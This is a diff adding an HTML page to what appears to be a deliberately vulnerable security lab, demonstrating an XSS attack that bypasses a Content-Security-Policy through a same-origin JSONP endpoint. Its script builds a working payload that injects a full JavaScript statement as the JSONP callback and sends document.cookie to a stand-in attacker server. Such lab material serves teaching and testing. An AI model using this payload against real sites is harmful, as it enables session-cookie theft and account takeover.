@@ -1,0 +1,56 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>CSP Bypass &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>CSP-Bypass XSS (#17)</h1>
+    <div id="flagbar"></div>
+    <div class="box">
+      <p class="muted">
+        The iframe below loads a page served by the backend with a real
+        <code>Content-Security-Policy</code> header (check your Network tab). That page
+        renders a "comment" param RAW into its own HTML -- its only defence is the CSP
+        header on that same response.
+      </p>
+      <p class="muted">
+        The comment we're sending is a <code>&lt;script src&gt;</code> tag pointing at a
+        JSONP-style endpoint on the SAME origin (<code>localhost:8080</code>), which the
+        VULNERABLE CSP whitelists broadly for scripts. The "callback" value isn't a
+        function name at all -- it's a whole JS statement.
+      </p>
+      <button id="load">Load the trusted page with the injected comment</button>
+    </div>
+    <div class="box">
+      <h3>The trusted page (real response, real CSP header)</h3>
+      <iframe id="target" style="width:100%; height:160px; border:1px solid #999;"></iframe>
+      <p class="muted">Watch the <a href="http://localhost:4000" target="_blank">attacker server dashboard</a> -- if the script ran, your cookie shows up there.</p>
+    </div>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">csp_bypass: ' + (isVulnerable('csp_bypass') ? 'VULNERABLE' : 'fixed') + '</div>');
+    });
+
+    $('#load').on('click', function () {
+      // The "callback" is a full JS statement, not a function name --
+      // that's the actual exploit. It fetches the cookie from the iframe's
+      // own (same-origin-with-backend) page and sends it to the attacker.
+      var maliciousCallback =
+        "fetch('" + ATTACKER_BASE + "/capture?attack=csp_bypass&cookie='+document.cookie);0";
+      var scriptTag = '<script src="' + API_BASE + '/api/csp-demo/jsonp?callback=' +
+        encodeURIComponent(maliciousCallback) + '"><\/script>';
+
+      var pageUrl = API_BASE + '/api/csp-demo/page?comment=' + encodeURIComponent(scriptTag);
+      document.getElementById('target').src = pageUrl;
+    });
+  </script>
+</body>
+</html>
